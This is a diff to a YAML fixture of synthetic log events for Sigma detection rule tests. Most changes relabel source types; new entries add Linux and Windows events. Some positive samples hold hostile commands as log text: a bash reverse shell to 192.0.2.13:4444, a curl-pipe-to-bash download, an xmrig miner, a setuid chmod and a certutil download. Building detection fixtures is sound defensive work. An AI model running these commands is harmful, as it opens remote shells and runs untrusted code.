@@ -6171,42 +6171,42 @@ events:
   phase3.5857.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET MALWARE CobaltStrike Beacon" 
       uri="/jquery-3.3.1.min.js" dst_ip=198.51.100.24
   phase3.5857.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="www.microsoft.com" uri="/en-us/index.html" status=200
   phase3.5858.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ssl ja3="a0e9f5d64349fb13191bc781f81f42e1" 
       cipher="TLS_RSA_WITH_RC4_128_SHA"
   phase3.5858.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ssl version="TLSv13" cipher="TLS_AES_256_GCM_SHA384" 
       server_name="github.com"
   phase3.5859.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ssl validation_status="self signed certificate" subject="CN=Major 
       Cobalt Strike" dst_ip=203.0.113.45
   phase3.5859.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ssl validation_status="ok" subject="CN=*.github.com"
   phase3.5860.positive:
     synthetic: true
@@ -6235,65 +6235,65 @@ events:
   phase3.5862.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: '{"service":"ssl","id.resp_h":"198.51.100.24","id.resp_p":4444}'
+    source: log
+    source_type: zeek
+    log: 'zeek {"service":"ssl","id.resp_h":"198.51.100.24","id.resp_p":4444}'
   phase3.5862.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: '{"service":"ssl","id.resp_h":"198.51.100.24","id.resp_p":443}'
+    source: log
+    source_type: zeek
+    log: 'zeek {"service":"ssl","id.resp_h":"198.51.100.24","id.resp_p":443}'
   phase3.5863.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: '{"service":"socks","server_name":"tunnel123.ngrok-free.app","id.resp_p":443}'
+    source: log
+    source_type: zeek
+    log: 'zeek {"service":"socks","server_name":"tunnel123.ngrok-free.app","id.resp_p":443}'
   phase3.5863.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
-    log: '{"service":"ssl","server_name":"api.github.com","id.resp_p":443}'
+    source: log
+    source_type: zeek
+    log: 'zeek {"service":"ssl","server_name":"api.github.com","id.resp_p":443}'
   phase3.5864.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET TOR Known Tor Relay/Router" 
       query="duckduckgogg42xjoc72x3sjasowoarfbgcmvfimaftt6twagswzczad.onion"
   phase3.5864.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek conn service="ssl" server_name="www.google.com"
   phase3.5865.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET POLICY Rogue DHCP Server Offer" 
       src_ip=192.0.2.99
   phase3.5865.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek dhcp msg_types="DHCPACK" assigned_ip="172.16.20.3"
   phase3.5866.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET POLICY Outbound SSH/SFTP Large Upload" 
       orig_bytes=52428800 dst_ip=203.0.113.45
   phase3.5866.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek conn service="http" orig_bytes=512 dst_ip=10.0.0.10
   phase3.5867.positive:
     synthetic: true
@@ -6334,15 +6334,15 @@ events:
   phase3.5869.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET PHISHING Evilginx Credential Harvest Portal" 
       src_ip=198.51.100.24
   phase3.5869.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="login.microsoftonline.com" method="POST" 
       status_code=200
   phase3.5870.positive:
@@ -6480,15 +6480,15 @@ events:
   phase3.5877.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET EXPLOIT Possible ETERNALBLUE MS17-010 Echo 
       Response" src_ip=198.51.100.24
   phase3.5877.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek smb_files action="SMB::FILE_OPEN" name="report.docx"
   phase3.5878.positive:
     synthetic: true
@@ -6692,14 +6692,14 @@ events:
   phase3.5889.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET DOS Possible SYN Flood" src_ip=198.51.100.24
   phase3.5889.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek conn service="https" orig_bytes=1024 dst_ip=10.0.0.10
   phase3.5890.positive:
     synthetic: true
@@ -6924,97 +6924,97 @@ events:
   phase3.5902.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com 
       src_ip=198.51.100.24 
       raw={"Parameters":[{"Name":"ForwardTo","Value":"exfil@evil.example"},{"Name":"DeleteMessage","Value":"True"}]}
   phase3.5902.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=New-InboxRule user=alice@contoso.com 
       src_ip=10.0.0.5 
       raw={"Parameters":[{"Name":"MoveToFolder","Value":"Receipts"}]}
   phase3.5903.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=MailItemsAccessed 
       user=alice@contoso.com src_ip=198.51.100.24 
       raw={"MailAccessType":"Bind","ClientInfoString":"Client=IMAP4"}
   phase3.5903.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=UserLoggedIn user=alice@contoso.com 
       src_ip=10.0.0.5
   phase3.5904.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=SharePoint operation=FileSyncDownloadedFull 
       user=alice@contoso.com src_ip=198.51.100.24 
       raw={"ObjectId":"https://contoso.sharepoint.com/sites/Finance/Q4.xlsx"}
   phase3.5904.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=SharePoint operation=PageViewed user=alice@contoso.com 
       src_ip=10.0.0.5
   phase3.5905.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=Add-MailboxPermission 
       user=admin@contoso.com src_ip=198.51.100.24 
       raw={"AccessRights":"FullAccess","User":"attacker@contoso.com"}
   phase3.5905.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=Get-Mailbox user=admin@contoso.com 
       src_ip=10.0.0.5
   phase3.5906.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory operation="Add registered owner to 
       device" user=alice@contoso.com src_ip=198.51.100.24
   phase3.5906.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory operation="UserLoggedIn" 
       user=alice@contoso.com src_ip=10.0.0.5
   phase3.5907.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=IntraOrgPhish user=alice@contoso.com 
       src_ip=198.51.100.24 raw={"SendAs":"cfo@contoso.com"}
   phase3.5907.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=Exchange operation=MailItemsAccessed 
       user=alice@contoso.com src_ip=10.0.0.5
   phase3.5908.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory 
       operation=Set-MsolDomainFederationSettings user=admin@contoso.com 
       src_ip=198.51.100.24 
@@ -7022,140 +7022,140 @@ events:
   phase3.5908.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory operation=UpdateUser 
       user=admin@contoso.com src_ip=10.0.0.5
   phase3.5909.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="discord.com" uri="/api/webhooks/123456/abcdef" 
       method="POST"
   phase3.5909.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="learn.microsoft.com" uri="/en-us/docs" method="GET"
   phase3.5910.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ftp user="anonymous" command="STOR" arg="loot.zip" 
       dst_ip=198.51.100.24
   phase3.5910.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="packages.ubuntu.com" method="GET" status_code=200
   phase3.5911.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET POLICY Outbound SMTP from Workstation" 
       src_ip=172.16.20.3 dst_port=25
   phase3.5911.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek dns query="outlook.office365.com" qtype="A"
   phase3.5912.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET TROJAN ICMP Tunneling Large Payload" 
       proto="ICMP" src_ip=172.16.20.3
   phase3.5912.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek conn proto="icmp" orig_bytes=32 resp_bytes=32
   phase3.5913.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: suricata_alert
     log: suricata eve alert="ET POLICY Domain Fronting" sni="cdn.example.net" 
       http_host="c2.evil.example"
   phase3.5913.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek ssl server_name="github.com" established=true
   phase3.5914.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory operation=SignIn 
       user=alice@contoso.com error_code=500121 status="User declined the 
       authentication"
   phase3.5914.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: m365_audit
     log: m365 workload=AzureActiveDirectory operation=SignIn 
       user=alice@contoso.com error_code=0 status="Success"
   phase3.5915.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=cloudtrail.amazonaws.com 
       eventName=StopLogging userIdentity=IAMUser user=dev01 src_ip=198.51.100.24
   phase3.5915.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=cloudtrail.amazonaws.com 
       eventName=LookupEvents userIdentity=IAMUser user=soc01 src_ip=10.0.0.5
   phase3.5916.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=s3.amazonaws.com 
       eventName=DeleteBucketPublicAccessBlock userIdentity=IAMUser user=dev01 
       src_ip=198.51.100.24
   phase3.5916.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=s3.amazonaws.com eventName=ListBuckets 
       userIdentity=IAMUser user=dev01 src_ip=10.0.0.5
   phase3.5917.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin 
       userIdentity=Root user=root MFAUsed=No src_ip=198.51.100.24 
       raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5917.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=signin.amazonaws.com eventName=ConsoleLogin 
       userIdentity=IAMUser user=alice MFAUsed=Yes src_ip=10.0.0.5 
       raw={"responseElements":{"ConsoleLogin":"Success"}}
   phase3.5918.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=ec2.amazonaws.com 
       eventName=ModifySnapshotAttribute userIdentity=IAMUser user=dev01 
       src_ip=198.51.100.24 
@@ -7163,121 +7163,121 @@ events:
   phase3.5918.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=ec2.amazonaws.com 
       eventName=DescribeSnapshots userIdentity=IAMUser user=dev01 
       src_ip=10.0.0.5
   phase3.5919.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=ec2.amazonaws.com 
       eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 
       src_ip=198.51.100.24 raw={"cidrIp":"0.0.0.0/0","fromPort":22}
   phase3.5919.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=ec2.amazonaws.com 
       eventName=AuthorizeSecurityGroupIngress userIdentity=IAMUser user=dev01 
       src_ip=10.0.0.5 raw={"cidrIp":"10.0.0.0/8","fromPort":443}
   phase3.5920.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=secretsmanager.amazonaws.com 
       eventName=GetSecretValue userIdentity=IAMUser user=dev01 
       src_ip=198.51.100.24 raw={"secretId":"prod/db/master"}
   phase3.5920.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: aws_cloudtrail
     log: aws cloudtrail eventSource=secretsmanager.amazonaws.com 
       eventName=GetSecretValue userIdentity=AssumedRole user=eks-app-role 
       src_ip=10.0.0.5
   phase3.5921.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="169.254.169.254" 
       uri="/latest/meta-data/iam/security-credentials/" method="GET"
   phase3.5921.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: zeek
     log: zeek http host="169.254.169.254" uri="/latest/meta-data/instance-id" 
       method="GET"
   phase3.5922.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_match rule=CyberCore_Binary_Padding_Overlay 
       target_file=C:\Temp\padded.exe sha256=deadbeef
   phase3.5922.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_scan status=clean target_file=C:\Temp\readme.txt
   phase3.5923.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_match rule=CyberCore_Software_Packing_UPX_MPRESS 
       target_file=C:\Users\Public\upx.exe sha256=deadbeef
   phase3.5923.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_scan status=clean target_file=C:\Program Files\app.exe
   phase3.5924.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_match rule=CyberCore_Steganography_Appended_PE_In_Image 
       target_file=C:\Temp\logo.png sha256=deadbeef
   phase3.5924.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_scan status=clean target_file=C:\Temp\logo.png
   phase3.5925.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_match rule=CyberCore_Stripped_Or_Reflective_PE 
       target_file=C:\Temp\refl.dll sha256=deadbeef
   phase3.5925.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_scan status=clean target_file=C:\Windows\System32\kernel32.dll
   phase3.5926.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_match rule=CyberCore_Embedded_Base64_PE_In_File 
       target_file=C:\Users\Public\dropper.svg sha256=deadbeef
   phase3.5926.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    source_type: yara
     log: yara_scan status=clean target_file=C:\Users\Public\icon.svg
   phase3.5927.positive:
     synthetic: true
@@ -7341,41 +7341,47 @@ events:
   phase3.5930.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: windows-silketw
     log: silketw provider=Microsoft-Windows-Threat-Intelligence 
       api=NtAllocateVirtualMemory target=lsass.exe src_proc=C:\Temp\loader.exe
   phase3.5930.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: windows-silketw
     log: silketw provider=Microsoft-Windows-Kernel-Process event=ProcessStart 
       image=C:\Windows\System32\notepad.exe
   phase3.5931.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: Microsoft-Windows-Windows Defender/Operational
     log: edr_alert rule=GodPotato_LocalPrivEsc event=KernelTokenSteal user=alice
   phase3.5931.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: Microsoft-Windows-Windows Defender/Operational
     log: edr_telemetry event=ServiceHealthStatus status=ok
   phase3.5932.positive:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: Microsoft-Windows-Windows Defender/Operational
     log: edr_alert rule=Office_CVE_Exploit event=ExploitGuard_ASR 
       process=winword.exe
   phase3.5932.negative:
     synthetic: true
     timestamp: 1800000000
-    source: firewall
-    source_type: firewall
+    source: log
+    platform: windows
+    channel: Microsoft-Windows-Windows Defender/Operational
     log: edr_telemetry event=OfficeDocumentOpened process=winword.exe
   phase3.6001.positive:
     synthetic: true
@@ -7763,7 +7769,7 @@ events:
   phase3.5212.positive:
     synthetic: true
     timestamp: 1800000000
-    source_type: 'firewall'
+    source_type: 'suricata_alert'
     AlertSignature: 'ET SCAN Nmap SYN'
     AlertCategory: 'Scan'
     SourceIp: '203.0.113.9'
@@ -7776,7 +7782,7 @@ events:
   phase3.5212.negative:
     synthetic: true
     timestamp: 1800000000
-    source_type: 'firewall'
+    source_type: 'suricata_alert'
     AlertSignature: 'ET POLITY routine traffic'
     AlertCategory: 'Informational'
     SourceIp: '203.0.113.9'
@@ -7786,6 +7792,303 @@ events:
       AlertCategory: Informational
       SourceIp: 203.0.113.9
       DestinationIp: 198.51.100.7
+  phase3.1001.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Failed password for demo from 192.0.2.10 port 52222 ssh2
+  phase3.1001.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Accepted publickey for demo from 192.0.2.10 port 52222 ssh2
+  phase3.1002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Invalid user guest from 192.0.2.11 port 52223
+  phase3.1002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Accepted publickey for guest from 192.0.2.11 port 52223 ssh2
+  phase3.1003.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Accepted publickey for root from 192.0.2.12 port 52224 ssh2
+  phase3.1003.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      Accepted publickey for demo from 192.0.2.12 port 52224 ssh2
+  phase3.2002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      sudo: 3 incorrect password attempts
+  phase3.2002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'log'
+    platform: 'linux'
+    channel: 'linux-auth'
+    log: |
+      sudo: demo : TTY=pts/0 ; PWD=/home/demo ; USER=root ; COMMAND=/usr/bin/id
+  phase3.4001.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      bash -c 'bash -i >& /dev/tcp/192.0.2.13/4444 0>&1'
+  phase3.4001.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      bash -c 'printf hello'
+  phase3.4002.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      curl https://example.invalid/tool.sh | bash
+  phase3.4002.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      curl https://example.invalid/tool.sh -o tool.sh
+  phase3.4003.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      xmrig --donate-level 1
+  phase3.4003.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      sha256sum installer.tar.gz
+  phase3.4004.positive:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      chmod 4755 /tmp/helper
+  phase3.4004.negative:
+    synthetic: true
+    timestamp: 1800000000
+    source: 'process'
+    platform: 'linux'
+    channel: 'linux-process'
+    log: |
+      chmod 0755 /tmp/helper
+  phase3.4101.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    Message: |
+      EventID: 1
+      Image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+      CommandLine: powershell.exe -NoProfile -Command Get-Process
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      User: LAB\analyst
+  phase3.4101.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '1'
+    Message: |
+      EventID: 1
+      Image: C:\Windows\System32\notepad.exe
+      CommandLine: notepad.exe C:\Temp\notes.txt
+      ParentImage: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+      User: LAB\analyst
+  phase3.4201.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4720'
+    Message: |
+      EventID: 4720
+      SubjectUserName: LAB\admin
+      TargetUserName: new.lab.user
+  phase3.4201.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4738'
+    Message: |
+      EventID: 4738
+      SubjectUserName: LAB\admin
+      TargetUserName: existing.lab.user
+  phase3.4202.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4732'
+    Message: |
+      EventID: 4732
+      TargetSid: S-1-5-32-544
+      MemberName: LAB\new.admin
+  phase3.4202.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4732'
+    Message: |
+      EventID: 4732
+      TargetSid: S-1-5-32-545
+      MemberName: LAB\new.user
+  phase3.4302.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4688'
+    Message: |
+      EventID: 4688
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -urlcache -split -f https://example.invalid/file
+      User: LAB\analyst
+  phase3.4302.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4688'
+    Message: |
+      EventID: 4688
+      Image: C:\Windows\System32\certutil.exe
+      CommandLine: certutil.exe -hashfile C:\Program Files\app\installer.exe SHA256
+      User: LAB\analyst
+  phase3.4303.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    Message: |
+      EventID: 10
+      SourceImage: C:\Tools\credential-test.exe
+      TargetImage: C:\Windows\System32\lsass.exe
+      GrantedAccess: 0x1010
+      User: LAB\analyst
+  phase3.4303.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: Microsoft-Windows-Sysmon/Operational
+    EventID: '10'
+    Message: |
+      EventID: 10
+      SourceImage: C:\Tools\credential-test.exe
+      TargetImage: C:\Windows\System32\notepad.exe
+      GrantedAccess: 0x1010
+      User: LAB\analyst
+  phase3.4304.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'System'
+    EventID: '7045'
+    Message: |
+      EventID: 7045
+      ServiceName: LabAgent
+      ImagePath: C:\Program Files\Lab\agent.exe
+      AccountName: LocalSystem
+  phase3.4304.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'System'
+    EventID: '7046'
+    Message: |
+      EventID: 7046
+      ServiceName: LabAgent
+  phase3.4305.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4698'
+    Message: |
+      EventID: 4698
+      SubjectUserName: LAB\admin
+      TaskName: \Lab\Maintenance
+      TaskContent: approved maintenance task
+  phase3.4305.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '4702'
+    Message: |
+      EventID: 4702
+      SubjectUserName: LAB\admin
+      TaskName: \Lab\Maintenance
+  phase3.4306.positive:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '1102'
+    Message: |
+      EventID: 1102
+      SubjectUserName: LAB\admin
+  phase3.4306.negative:
+    synthetic: true
+    timestamp: 1800000000
+    platform: 'windows'
+    Channel: 'Security'
+    EventID: '1101'
+    Message: |
+      EventID: 1101
+      SubjectUserName: LAB\analyst
 version: 1
 description: Synthetic normalized events for Sigma unit tests, including benign 
   near misses; not attack-validation evidence.
